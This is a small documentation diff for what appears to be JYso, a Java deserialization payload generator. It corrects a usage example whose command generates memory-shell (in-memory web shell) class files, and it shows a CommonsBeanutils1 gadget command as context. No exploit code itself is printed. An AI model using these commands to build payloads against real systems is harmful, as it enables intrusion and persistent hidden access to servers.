@@ -19,5 +19,5 @@ java -jar JYso-[version].jar -y -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThread' 
 生成内存马类文件，来配合别的工具利用。
 
 ```
--y -g [Gadget] -p "[E-EX-MS-MemShellClass]" -gen
+java -jar JYso-[version].jar -y -g [Gadget] -p "[E-EX-MS-MemShellClass]" -gen
 ```
